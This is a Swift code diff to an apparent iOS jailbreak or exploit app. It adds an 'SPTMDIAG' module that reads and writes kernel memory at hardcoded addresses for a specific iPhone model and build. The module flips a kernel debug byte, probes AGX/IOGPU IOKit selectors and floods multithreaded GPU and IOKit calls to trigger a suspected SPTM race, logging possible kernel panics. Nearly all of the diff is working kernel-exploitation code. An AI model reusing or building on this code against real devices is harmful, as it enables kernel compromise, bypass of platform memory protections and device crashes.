@@ -6,6 +6,7 @@
 //
 
 import Combine
+import Metal
 import Foundation
 import Darwin
 import notify
@@ -63,6 +64,7 @@ private func clearImmutableForOverwriteIfNeeded(path: String) -> String? {
 }
 
 final class laramgr: ObservableObject {
+    var diagAgxKobj: UInt64 = 0
     // Not observed by any view; keeping it out of @Published avoids invalidating
     // every mgr observer on each log line. Bounded because LogsView uses lara.log.
     var log: String = ""
@@ -252,6 +254,10 @@ final class laramgr: ObservableObject {
                     globallogger.log(String(format: "(ds) kernel_base:  0x%llx", self.kernbase))
                     globallogger.log(String(format: "(ds) kernel_slide: 0x%llx", self.kernslide))
                     globallogger.divider()
+                    self.rcinit(process: "SpringBoard", migbypass: false) { [weak self] ok in
+                        self?.logmsg("[SPTMDIAG] rcinit ok=\(ok)")
+                        self?.runSPTMDiag()
+                    }
                     if !self.sceneIsActive {
                         // The carrier was suspended (or refused setup) while
                         // backgrounded; allow the foreground path to restore it.
@@ -294,6 +300,532 @@ final class laramgr: ObservableObject {
         }
     }
     
+    func diagDumpObject(_ tag: String, _ obj: UInt64) {
+        var head = "[SPTMDIAG] \(tag) head:"
+        for off in stride(from: 0, through: 0x40, by: 8) {
+            head += String(format: " +%x=%llx", off, ds_kread64(obj + UInt64(off)))
+        }
+        self.logmsg(head)
+        var body = "[SPTMDIAG] \(tag) body:"
+        for off in stride(from: 0x1e0, through: 0x320, by: 8) {
+            body += String(format: " +%x=%llx", off, ds_kread64(obj + UInt64(off)))
+        }
+        self.logmsg(body)
+        var watch = "[SPTMDIAG] \(tag) ptrv:"
+        for off in stride(from: 0x1e0, through: 0x320, by: 8) {
+            let v = ds_kread64(obj + UInt64(off))
+            if v >= 0xffffff0000000000 { watch += String(format: " %x->%llx", off, ds_kread64(v)) }
+        }
+        self.logmsg(watch)
+    }
+
+    func diagIOKit() {
+        guard let h = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY) else { return }
+        typealias MatchingFn = @convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?
+        typealias GetSvcFn = @convention(c) (UInt32, UnsafeRawPointer?) -> UInt32
+        typealias IterFn = @convention(c) (UInt32, UnsafePointer<CChar>, UnsafeMutablePointer<UInt32>) -> Int32
+        typealias NextFn = @convention(c) (UInt32) -> UInt32
+        typealias GetIDFn = @convention(c) (UInt32, UnsafeMutablePointer<UInt64>) -> Int32
+        typealias GetNameFn = @convention(c) (UInt32, UnsafeMutablePointer<CChar>) -> Int32
+        typealias ParentFn = @convention(c) (UInt32, UnsafePointer<CChar>, UnsafeMutablePointer<UInt32>) -> Int32
+        typealias ReleaseFn = @convention(c) (UInt32) -> Int32
+        guard let sMatch = dlsym(h, "IOServiceMatching"), let sGet = dlsym(h, "IOServiceGetMatchingService"),
+              let sChild = dlsym(h, "IORegistryEntryGetChildIterator"), let sNext = dlsym(h, "IOIteratorNext"),
+              let sID = dlsym(h, "IORegistryEntryGetRegistryEntryID"), let sName = dlsym(h, "IORegistryEntryGetName"),
+              let sParent = dlsym(h, "IORegistryEntryGetParentEntry"), let sRel = dlsym(h, "IOObjectRelease") else { return }
+        let match = unsafeBitCast(sMatch, to: MatchingFn.self)
+        let get = unsafeBitCast(sGet, to: GetSvcFn.self)
+        let childIter = unsafeBitCast(sChild, to: IterFn.self)
+        let next = unsafeBitCast(sNext, to: NextFn.self)
+        let getID = unsafeBitCast(sID, to: GetIDFn.self)
+        let getName = unsafeBitCast(sName, to: GetNameFn.self)
+        let parentFn = unsafeBitCast(sParent, to: ParentFn.self)
+        let rel = unsafeBitCast(sRel, to: ReleaseFn.self)
+        func nm(_ e: UInt32) -> String {
+            var b = [CChar](repeating: 0, count: 128)
+            _ = getName(e, &b)
+            return String(cString: b)
+        }
+        func eid(_ e: UInt32) -> UInt64 {
+            var v: UInt64 = 0
+            _ = getID(e, &v)
+            return v
+        }
+        func dumpChildren(_ e: UInt32, _ tag: String) {
+            var it: UInt32 = 0
+            let kr = "IOService".withCString { childIter(e, $0, &it) }
+            if kr != 0 { self.dlog("[SPTMDIAG] \(tag) children kr=\(kr)"); return }
+            var n = 0
+            while true {
+                let c = next(it)
+                if c == 0 { break }
+                self.dlog("[SPTMDIAG] \(tag) child: \(nm(c)) id=\(eid(c))")
+                n += 1
+                if n > 60 { break }
+                _ = rel(c)
+            }
+            _ = rel(it)
+        }
+        var svc: UInt32 = 0
+        for cls in ["AGXAcceleratorG13", "AGXAccelerator", "IOGPU"] {
+            if let d = cls.withCString({ match($0) }) {
+                let s0 = get(0, d)
+                if s0 != 0 { svc = s0; self.dlog("[SPTMDIAG] agx matched cls=\(cls) svc=\(s0) name=\(nm(s0)) id=\(eid(s0))"); break }
+            }
+        }
+        if svc == 0 { self.dlog("[SPTMDIAG] agx service none"); return }
+        let tk = ds_krw_task()
+        let kobj = task_get_ipc_port_kobject(tk, svc)
+        self.diagAgxKobj = kobj
+        self.dlog(String(format: "[SPTMDIAG] agx task=%llx kobj=%llx", tk, kobj))
+        if kobj != 0 {
+            self.diagDumpObject("agxobj", kobj)
+            self.diagPtrs("agxobj", kobj, 0x800)
+        }
+        dumpChildren(svc, "agx")
+        var parent: UInt32 = 0
+        let kp = "IOService".withCString { parentFn(svc, $0, &parent) }
+        if kp == 0 && parent != 0 {
+            self.dlog("[SPTMDIAG] agx parent: \(nm(parent)) id=\(eid(parent))")
+            dumpChildren(parent, "agxparent")
+            _ = rel(parent)
+        } else {
+            self.dlog("[SPTMDIAG] agx parent kr=\(kp)")
+        }
+        _ = rel(svc)
+    }
+
+
+    func diagPtrs(_ tag: String, _ obj: UInt64, _ limit: Int) {
+        for off in stride(from: 0, to: limit, by: 8) {
+            let v = ds_kread64(obj + UInt64(off))
+            if v >= 0xffffff0000000000 && v < 0xfffffffe00000000 {
+                self.dlog(String(format: "[SPTMDIAG] %@ +%x=%llx first=%llx", tag, off, v, ds_kread64(v)))
+            }
+        }
+    }
+
+    func diagSptmCounter(_ name: String) -> (UInt64, Int32) {
+        var v: UInt64 = 0
+        var sz = MemoryLayout<UInt64>.size
+        errno = 0
+        let r = name.withCString { sysctlbyname($0, &v, &sz, nil, 0) }
+        let e = errno
+        return r == 0 ? (v, 0) : (0xdeadbeefdeadbeef, e)
+    }
+
+    func diagSptmCounters(_ tag: String) {
+        let names = ["RETYPES", "SWWA_TLBI_ASID", "SWWA_TLBI_ALL", "UAT_UNMAP_PROCESSED", "UAT_UNMAP_MARKED", "UAT_UNMAP_UNMARKED"]
+        var line = "[SPTMDIAG] sptmctr \(tag):"
+        for n in names {
+            let (v, e) = self.diagSptmCounter("kern.sptm.event_counters." + n)
+            if e == 0 { line += String(format: " %@=%llu", n, v) }
+            else { line += String(format: " %@=ERR%u", n, e) }
+        }
+        self.logmsg(line)
+    }
+
+    func diagSnap(_ base: UInt64, _ len: Int) -> [UInt64] {
+        var a = [UInt64]()
+        a.reserveCapacity(len / 8)
+        for off in stride(from: 0, to: len, by: 8) { a.append(ds_kread64(base + UInt64(off))) }
+        return a
+    }
+
+    func diagDiffSnap(_ tag: String, _ base: UInt64, _ a: [UInt64], _ b: [UInt64]) {
+        var n = 0
+        for i in 0..<min(a.count, b.count) {
+            if a[i] != b[i] {
+                self.dlog(String(format: "[SPTMDIAG] diff %@ +%x %llx -> %llx", tag, i * 8, a[i], b[i]))
+                n += 1
+            }
+        }
+        self.dlog("[SPTMDIAG] diff \(tag) changed=\(n) of \(a.count)")
+    }
+
+    func diagTriggerMetal() {
+        guard let dev = MTLCreateSystemDefaultDevice() else { self.dlog("[SPTMDIAG] metal no device"); return }
+        self.dlog("[SPTMDIAG] metal dev=\(dev.name)")
+        var rpso: MTLRenderPipelineState? = nil
+        var rtex: MTLTexture? = nil
+        let rsrc = "#include <metal_stdlib>\nusing namespace metal;\nvertex float4 vmain(uint vid [[vertex_id]]) { return float4(float(vid), 0.0, 0.0, 1.0); }\nfragment float4 fmain() { return float4(1.0, 0.0, 0.0, 1.0); }\n"
+        if let lib = try? dev.makeLibrary(source: rsrc, options: nil),
+           let vf = lib.makeFunction(name: "vmain"), let ff = lib.makeFunction(name: "fmain") {
+            let pd = MTLRenderPipelineDescriptor()
+            pd.vertexFunction = vf
+            pd.fragmentFunction = ff
+            pd.colorAttachments[0].pixelFormat = .bgra8Unorm
+            rpso = try? dev.makeRenderPipelineState(descriptor: pd)
+        }
+        let td = MTLTextureDescriptor.texture2DDescriptor(pixelFormat: .bgra8Unorm, width: 64, height: 64, mipmapped: false)
+        td.usage = [.renderTarget]
+        rtex = dev.makeTexture(descriptor: td)
+        self.dlog("[SPTMDIAG] metal render pso=\(rpso != nil ? 1 : 0) tex=\(rtex != nil ? 1 : 0)")
+        let cp = FileManager.default.urls(for: .documentDirectory, in: .userDomainMask)[0].appendingPathComponent("sptm_race.checkpoint")
+        if FileManager.default.fileExists(atPath: cp.path) { self.dlog("[SPTMDIAG] previous trigger checkpoint present (possible panic)") }
+        self.diagSptmCounters("before")
+        let slide = self.kernslide
+        let gbase = 0xfffffff00ad76000 + slide
+        let snapG0 = self.diagSnap(gbase, 0x800)
+        let snapA0 = self.diagAgxKobj != 0 ? self.diagSnap(self.diagAgxKobj, 0x800) : []
+        try? "SPTMRACE".write(to: cp, atomically: true, encoding: .utf8)
+        let stop = DiagStop()
+        self.dlog("[SPTMDIAG] metal control wait 6s (no trigger)")
+        DispatchQueue.global().asyncAfter(deadline: .now() + 6) {
+            let snapGc = self.diagSnap(gbase, 0x800)
+            self.diagDiffSnap("ctrl_ioat", gbase, snapG0, snapGc)
+            var snapAc: [UInt64] = []
+            if self.diagAgxKobj != 0 && !snapA0.isEmpty {
+                snapAc = self.diagSnap(self.diagAgxKobj, 0x800)
+                self.diagDiffSnap("ctrl_agxobj", self.diagAgxKobj, snapA0, snapAc)
+            }
+            for tid in 0..<4 {
+                DispatchQueue.global(qos: .userInitiated).async {
+                    var n = 0
+                    let t0 = Date()
+                    while !stop.stop && Date().timeIntervalSince(t0) < 30 {
+                        autoreleasepool { _ = dev.makeCommandQueue() }
+                        n += 1
+                        usleep(2000)
+                    }
+                    self.dlog("[SPTMDIAG] metal churn done tid=\(tid) n=\(n)")
+                }
+            }
+            DispatchQueue.global(qos: .utility).async {
+                guard let q = dev.makeCommandQueue() else { return }
+                var n = 0
+                let t0 = Date()
+                while !stop.stop && Date().timeIntervalSince(t0) < 30 {
+                    autoreleasepool {
+                        if let cb = q.makeCommandBuffer() { cb.commit(); cb.waitUntilCompleted() }
+                    }
+                    n += 1
+                    usleep(40000)
+                }
+                self.dlog("[SPTMDIAG] metal idlewake done n=\(n)")
+            }
+            if let pso = rpso, let tex = rtex {
+                DispatchQueue.global(qos: .userInitiated).async {
+                    guard let rq = dev.makeCommandQueue() else { return }
+                    var rn = 0
+                    let rt0 = Date()
+                    while !stop.stop && Date().timeIntervalSince(rt0) < 30 {
+                        autoreleasepool {
+                            let cb = rq.makeCommandBuffer()
+                            let rp = MTLRenderPassDescriptor()
+                            rp.colorAttachments[0].texture = tex
+                            rp.colorAttachments[0].loadAction = .clear
+                            rp.colorAttachments[0].storeAction = .dontCare
+                            rp.colorAttachments[0].clearColor = MTLClearColor(red: 0, green: 0, blue: 0, alpha: 1)
+                            if let enc = cb?.makeRenderCommandEncoder(descriptor: rp) {
+                                enc.setRenderPipelineState(pso)
+                                enc.drawPrimitives(type: .triangle, vertexStart: 0, vertexCount: 3)
+                                enc.endEncoding()
+                            }
+                            cb?.commit()
+                            cb?.waitUntilCompleted()
+                        }
+                        rn += 1
+                    }
+                    self.dlog("[SPTMDIAG] metal render churn done n=\(rn)")
+                }
+            }
+            self.dlog("[SPTMDIAG] metal trigger armed 30s aggressive (after 6s control)")
+            DispatchQueue.global().asyncAfter(deadline: .now() + 31) {
+                stop.stop = true
+                self.diagSptmCounters("after")
+                let snapG1 = self.diagSnap(gbase, 0x800)
+                self.diagDiffSnap("ioat_globals", gbase, snapGc, snapG1)
+                if self.diagAgxKobj != 0 && !snapA0.isEmpty {
+                    let snapA1 = self.diagSnap(self.diagAgxKobj, 0x800)
+                    if snapAc.count == snapA1.count {
+                        self.diagDiffSnap("agxobj", self.diagAgxKobj, snapAc, snapA1)
+                    }
+                }
+                try? FileManager.default.removeItem(at: cp)
+            }
+        }
+    }
+
+    func diagIOGPUProbe() {
+        guard let h = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY) else { return }
+        typealias MatchFn = @convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?
+        typealias GetFn = @convention(c) (UInt32, UnsafeRawPointer?) -> UInt32
+        typealias OpenFn = @convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>) -> Int32
+        typealias ScalarFn = @convention(c) (UInt32, UInt32, UnsafePointer<UInt64>?, UInt32, UnsafeMutablePointer<UInt64>?, UnsafeMutablePointer<UInt32>?) -> Int32
+        typealias CloseFn = @convention(c) (UInt32) -> Int32
+        typealias MethodFn = @convention(c) (UInt32, UInt32, UnsafePointer<UInt64>?, UInt32, UnsafeRawPointer?, Int, UnsafeMutablePointer<UInt64>?, UnsafeMutablePointer<UInt32>?, UnsafeMutableRawPointer?, UnsafeMutablePointer<Int>?) -> Int32
+        guard let sM = dlsym(h, "IOServiceMatching"), let sG = dlsym(h, "IOServiceGetMatchingService"),
+              let sO = dlsym(h, "IOServiceOpen"), let sS = dlsym(h, "IOConnectCallScalarMethod"),
+              let sC = dlsym(h, "IOServiceClose"), let sMe = dlsym(h, "IOConnectCallMethod") else { self.dlog("[SPTMDIAG] gpuprobe dlsym fail"); return }
+        let match = unsafeBitCast(sM, to: MatchFn.self)
+        let get = unsafeBitCast(sG, to: GetFn.self)
+        let open = unsafeBitCast(sO, to: OpenFn.self)
+        let scalar = unsafeBitCast(sS, to: ScalarFn.self)
+        let close = unsafeBitCast(sC, to: CloseFn.self)
+        let method = unsafeBitCast(sMe, to: MethodFn.self)
+        for name in ["IOGPUDevice", "AGXAcceleratorG13P", "AGXAcceleratorG13"] {
+            guard let d = name.withCString({ match($0) }) else { continue }
+            let svc = get(0, d)
+            if svc == 0 { self.dlog("[SPTMDIAG] gpuprobe \(name): no service"); continue }
+            var conn: UInt32 = 0
+            let kr = open(svc, mach_task_self_, 1, &conn)
+            self.dlog("[SPTMDIAG] gpuprobe \(name): svc=\(svc) open_kr=\(kr) conn=\(conn)")
+            if kr == 0 && conn != 0 {
+                // sel 6: s_new_command_queue — struct in 0x410, struct out 16, no scalars
+                var qin = [UInt8](repeating: 0, count: 0x410)
+                var qout = [UInt8](repeating: 0, count: 16)
+                var qoutSz = 16
+                let r6 = qin.withUnsafeBytes { ip in
+                    qout.withUnsafeMutableBytes { op in
+                        method(conn, 6, nil, 0, ip.baseAddress, 0x410, nil, nil, op.baseAddress, &qoutSz)
+                    }
+                }
+                let qid = qout.withUnsafeBytes { $0.load(as: UInt64.self) }
+                self.dlog(String(format: "[SPTMDIAG] gpuprobe sel6 kr=0x%08x outSz=%d qid=%llu", UInt32(bitPattern: r6), qoutSz, qid))
+                if r6 == 0 {
+                    var sIn7: [UInt64] = [qid]
+                    let r7 = method(conn, 7, &sIn7, 1, nil, 0, nil, nil, nil, nil)
+                    self.dlog(String(format: "[SPTMDIAG] gpuprobe sel7 kr=0x%08x", UInt32(bitPattern: r7)))
+                }
+                // sel 8: s_new_resource — struct in 0x100 (size u64 at +72), struct out 0x1000
+                var rin = [UInt8](repeating: 0, count: 0x100)
+                rin.withUnsafeMutableBytes { $0.storeBytes(of: UInt64(0x4000), toByteOffset: 72, as: UInt64.self) }
+                var rout = [UInt8](repeating: 0, count: 0x1000)
+                var routSz = 0x1000
+                let r8 = rin.withUnsafeBytes { ip in
+                    rout.withUnsafeMutableBytes { op in
+                        method(conn, 8, nil, 0, ip.baseAddress, 0x100, nil, nil, op.baseAddress, &routSz)
+                    }
+                }
+                let rid = rout.withUnsafeBytes { $0.load(fromByteOffset: 36, as: UInt32.self) }
+                self.dlog(String(format: "[SPTMDIAG] gpuprobe sel8 kr=0x%08x outSz=%d rid=%u", UInt32(bitPattern: r8), routSz, rid))
+                if r8 == 0 {
+                    var sIn9: [UInt64] = [UInt64(rid)]
+                    let r9 = method(conn, 9, &sIn9, 1, nil, 0, nil, nil, nil, nil)
+                    self.dlog(String(format: "[SPTMDIAG] gpuprobe sel9 kr=0x%08x", UInt32(bitPattern: r9)))
+                }
+                // v21: IOKit queue (sel6/7) + resource (sel8/9) churn over the open connection
+                let ichurnStop = DiagStop()
+                for tid in 0..<3 {
+                    DispatchQueue.global(qos: .userInitiated).async {
+                        var n = 0
+                        let t0 = Date()
+                        while !ichurnStop.stop && Date().timeIntervalSince(t0) < 30 {
+                            var qin = [UInt8](repeating: 0, count: 0x410)
+                            var qout = [UInt8](repeating: 0, count: 16)
+                            var qsz = 16
+                            let rq = qin.withUnsafeBytes { ip in
+                                qout.withUnsafeMutableBytes { op in
+                                    method(conn, 6, nil, 0, ip.baseAddress, 0x410, nil, nil, op.baseAddress, &qsz)
+                                }
+                            }
+                            if rq == 0 {
+                                let q = qout.withUnsafeBytes { $0.load(as: UInt64.self) }
+                                var sa: [UInt64] = [q]
+                                _ = method(conn, 7, &sa, 1, nil, 0, nil, nil, nil, nil)
+                                n += 1
+                            } else { usleep(500) }
+                        }
+                        self.dlog("[SPTMDIAG] iokit qchurn done tid=\(tid) n=\(n)")
+                    }
+                }
+                for tid in 0..<2 {
+                    DispatchQueue.global(qos: .utility).async {
+                        var n = 0
+                        let t0 = Date()
+                        while !ichurnStop.stop && Date().timeIntervalSince(t0) < 30 {
+                            var rin = [UInt8](repeating: 0, count: 0x100)
+                            rin.withUnsafeMutableBytes { $0.storeBytes(of: UInt64(0x4000), toByteOffset: 72, as: UInt64.self) }
+                            var rout = [UInt8](repeating: 0, count: 0x1000)
+                            var rsz = 0x1000
+                            let rr = rin.withUnsafeBytes { ip in
+                                rout.withUnsafeMutableBytes { op in
+                                    method(conn, 8, nil, 0, ip.baseAddress, 0x100, nil, nil, op.baseAddress, &rsz)
+                                }
+                            }
+                            if rr == 0 {
+                                let rid = rout.withUnsafeBytes { $0.load(fromByteOffset: 36, as: UInt32.self) }
+                                var s9: [UInt64] = [UInt64(rid)]
+                                _ = method(conn, 9, &s9, 1, nil, 0, nil, nil, nil, nil)
+                                n += 1
+                            } else { usleep(500) }
+                        }
+                        self.dlog("[SPTMDIAG] iokit rchurn done tid=\(tid) n=\(n)")
+                    }
+                }
+                // v29: extra AGX connections, 2 qchurn threads each
+                for ci in 0..<3 {
+                    var c2: UInt32 = 0
+                    let kr2 = open(svc, mach_task_self_, 1, &c2)
+                    if kr2 == 0 && c2 != 0 {
+                        self.dlog("[SPTMDIAG] extra conn ci=\(ci) conn=\(c2)")
+                        for tid in 0..<2 {
+                            DispatchQueue.global(qos: .userInitiated).async {
+                                var n = 0
+                                let t0 = Date()
+                                while !ichurnStop.stop && Date().timeIntervalSince(t0) < 30 {
+                                    var qin = [UInt8](repeating: 0, count: 0x410)
+                                    var qout = [UInt8](repeating: 0, count: 16)
+                                    var qsz = 16
+                                    let rq = qin.withUnsafeBytes { ip in
+                                        qout.withUnsafeMutableBytes { op in
+                                            method(c2, 6, nil, 0, ip.baseAddress, 0x410, nil, nil, op.baseAddress, &qsz)
+                                        }
+                                    }
+                                    if rq == 0 {
+                                        let q = qout.withUnsafeBytes { $0.load(as: UInt64.self) }
+                                        var sa: [UInt64] = [q]
+                                        _ = method(c2, 7, &sa, 1, nil, 0, nil, nil, nil, nil)
+                                        n += 1
+                                    } else { usleep(500) }
+                                }
+                                self.dlog("[SPTMDIAG] extra qchurn ci=\(ci) tid=\(tid) n=\(n)")
+                            }
+                        }
+                    } else {
+                        self.dlog("[SPTMDIAG] extra open fail ci=\(ci) kr=\(kr2)")
+                    }
+                }
+                DispatchQueue.global().asyncAfter(deadline: .now() + 31) { ichurnStop.stop = true }
+                self.dlog("[SPTMDIAG] iokit churn armed 30s (3 qthreads + 2 rthreads)")
+            }
+            _ = close(svc)
+        }
+    }
+
+final class DiagStop { var stop = false }
+
+    // SPTM / IOUAT diagnostic snapshot (A14 iPhone13,1 / 24A446 static addresses, slide added)
+    func runSPTMDiag() {
+        let slide = self.kernslide
+        let st = ds_kread32(0xfffffff00ad76690 + slide)
+        let mode = ds_kread64(0xfffffff00ad76698 + slide)
+        let v6a8 = ds_kread64(0xfffffff00ad766a8 + slide)
+        let v6a0 = ds_kread64(0xfffffff00ad766a0 + slide)
+        let gpuobj = ds_kread64(0xfffffff007c52578 + slide)
+        let uat = ds_kread64(0xfffffff0270921b8 + slide)
+        // v26: SPTM runtime base = kernbase - 0x20000000 (from panic log SPTM load address);
+        // static global [0xfffffff0270921b8] is G, at SPTM image offset 0x8e1b8.
+        let gptrAddr = self.kernbase - 0x20000000 + 0x8e1b8
+        let uatG = ds_kread64(gptrAddr)
+        self.dlog(String(format: "[SPTMDIAG] Gptr addr=0x%016llx val=0x%016llx slide_ver=0x%016llx", gptrAddr, uatG, uat))
+        if uatG >= 0xffffff0000000000 {
+            var gd = "[SPTMDIAG] G:"
+            for off in stride(from: 0, to: 0x40, by: 8) { gd += String(format: " +%x=%llx", off, ds_kread64(uatG + UInt64(off))) }
+            for off in [0x60, 0x78, 0x80, 0x82, 0x138, 0x1a0, 0x638] { gd += String(format: " +%x=%llx", off, ds_kread64(uatG + UInt64(off))) }
+            self.dlog(gd)
+            let ttb = ds_kread64(uatG + 0x78)
+            var tb = "[SPTMDIAG] TTBAT ptr=0x\(String(ttb, radix: 16)):"
+            if ttb >= 0xffffff0000000000 { for i in 0..<8 { tb += String(format: " +%x=%llx", i * 8, ds_kread64(ttb + UInt64(i * 8))) } }
+            self.dlog(tb)
+            DispatchQueue.global(qos: .utility).asyncAfter(deadline: .now() + 40) {
+                if ttb < 0xffffff0000000000 { return }
+                var tb2 = "[SPTMDIAG] TTBAT-post:"
+                for i in 0..<8 { tb2 += String(format: " +%x=%llx", i * 8, ds_kread64(ttb + UInt64(i * 8))) }
+                self.dlog(tb2)
+            }
+            let hp = ds_kread64(uatG + 0x138)
+            self.dlog(String(format: "[SPTMDIAG] H=%016llx H0=%016llx H10=%016llx H18=%016llx H620=%016llx H638=%016llx", hp, ds_kread64(hp), ds_kread64(hp + 0x10), ds_kread64(hp + 0x18), ds_kread64(hp + 0x620), ds_kread64(hp + 0x638)))
+            if hp >= 0xffffff0000000000 {
+                DispatchQueue.global(qos: .userInitiated).async {
+                    var n = 0, fwc = 0, apc = 0, rises = 0
+                    var last: UInt64 = 0
+                    let deadline = Date().addingTimeInterval(30)
+                    while Date() < deadline {
+                        let v = ds_kread64(hp + 0x10)
+                        let f1 = (v >> 8) & 0xff
+                        let f0 = v & 0xff
+                        if f1 != 0 { fwc += 1 }
+                        if f0 != 0 { apc += 1 }
+                        if f1 != 0 && last == 0 { rises += 1 }
+                        last = f1
+                        n += 1
+                        if (n & 0xff) == 0 { usleep(100) }
+                    }
+                    self.dlog("[SPTMDIAG] Hlock n=\(n) fw=\(fwc) ap=\(apc) rises=\(rises)")
+                }
+                DispatchQueue.global(qos: .utility).async {
+                    var ns = 0
+                    var nz = 0
+                    var maxst: UInt32 = 0
+                    var hist = [Int](repeating: 0, count: 8)
+                    let deadline = Date().addingTimeInterval(36)
+                    while Date() < deadline {
+                        for i in 0..<65 {
+                            let v = UInt32(truncatingIfNeeded: ds_kread64(hp + 0x20 + UInt64(i * 24)))
+                            if v != 0 { nz += 1 }
+                            if v < 8 { hist[Int(v)] += 1 } else { hist[7] += 1 }
+                            if v > maxst { maxst = v }
+                        }
+                        ns += 1
+                        usleep(200_000)
+                    }
+                    self.dlog("[SPTMDIAG] Hflush samples=\(ns) nz=\(nz) max=\(maxst) h0=\(hist[0]) h1=\(hist[1]) h2=\(hist[2]) hx=\(hist[7])")
+                }
+            }
+        }
+        self.dlog("[SPTMDIAG] base=0x\(String(self.kernbase, radix: 16)) slide=0x\(String(slide, radix: 16))")
+        self.dlog(String(format: "[SPTMDIAG] iouat_status=0x%08x (1=on,2=off) iouat_mode=0x%016llx v6a8=0x%016llx v6a0=0x%016llx", st, mode, v6a8, v6a0))
+        self.dlog(String(format: "[SPTMDIAG] gpu_obj=0x%016llx uat_state=0x%016llx", gpuobj, uat))
+        var globs = "[SPTMDIAG] globs:"
+        for off in [0x690, 0x698, 0x6a0, 0x6a8, 0x6b0, 0x6b8] {
+            globs += String(format: " +%x=%llx", off, ds_kread64(0xfffffff00ad76000 + slide + UInt64(off)))
+        }
+        self.logmsg(globs)
+        // v22: enable IOUAT debug logging (byte 0xad766a0: bit0 verbose map/unmap, bit1 set/remove ctx id)
+        let dbgAddr = 0xfffffff00ad766a0 + slide
+        let dbgOld = ds_kread8(dbgAddr)
+        if (dbgOld & 0x2) == 0 {
+            ds_kwrite8(dbgAddr, dbgOld | 3)
+            let dbgNew = ds_kread8(dbgAddr)
+            self.dlog(String(format: "[SPTMDIAG] iouat dbg byte 0xad766a0: 0x%02x -> 0x%02x", dbgOld, dbgNew))
+        } else {
+            self.dlog(String(format: "[SPTMDIAG] iouat dbg byte 0xad766a0 already 0x%02x", dbgOld))
+        }
+        let v6b0 = ds_kread64(0xfffffff00ad76000 + slide + 0x6b0)
+        let v6b8 = ds_kread64(0xfffffff00ad76000 + slide + 0x6b8)
+        if v6b0 >= 0xffffff0000000000 { self.diagDumpObject("g6b0", v6b0) }
+        if v6b8 >= 0xffffff0000000000 { self.diagDumpObject("g6b8", v6b8) }
+        if v6a8 >= 0xffffff0000000000 { self.diagDumpObject("v6a8", v6a8) }
+        self.diagIOKit()
+        DispatchQueue.global(qos: .userInitiated).async {
+            if let sb = self.sbProc {
+                let p = Unmanaged.passUnretained(sb).toOpaque()
+                let g = lara_gpu_probe_with_rc(p)
+                self.dlog("[SPTMDIAG] sbprobe ret=\(g)")
+            } else {
+                self.dlog("[SPTMDIAG] sbprobe no sbProc")
+            }
+        }
+        DispatchQueue.global(qos: .userInitiated).async {
+            let n = lara_proc_census()
+            self.dlog("[SPTMDIAG] census n=\(n)")
+        }
+        self.diagIOGPUProbe()
+        self.diagTriggerMetal()
+        if gpuobj != 0 {
+            var head = "[SPTMDIAG] obj:"
+            for off in stride(from: 0, through: 0x40, by: 8) {
+                head += String(format: " +%x=%llx", off, ds_kread64(gpuobj + UInt64(off)))
+            }
+            self.logmsg(head)
+            var body = "[SPTMDIAG] obj1:"
+            for off in stride(from: 0x1e0, through: 0x320, by: 8) {
+                body += String(format: " +%x=%llx", off, ds_kread64(gpuobj + UInt64(off)))
+            }
+            self.logmsg(body)
+            var watch = "[SPTMDIAG] ptrv:"
+            for off in stride(from: 0x1e0, through: 0x320, by: 8) {
+                let v = ds_kread64(gpuobj + UInt64(off))
+                if v >= 0xffffff0000000000 {
+                    watch += String(format: " %x->%llx", off, ds_kread64(v))
+                }
+            }
+            self.logmsg(watch)
+        }
+    }
+
     func cancelRun() {
         guard dsrunning else { return }
         ds_request_cancel()
@@ -325,6 +857,12 @@ final class laramgr: ObservableObject {
             self.appendLog(message)
             globallogger.log(message)
         }
+    }
+
+    func dlog(_ message: String) {
+        let f = DateFormatter()
+        f.dateFormat = "HH:mm:ss.SSS"
+        logmsg("[\(f.string(from: Date()))] " + message)
     }
     
     func kread64(address: UInt64) -> UInt64 {
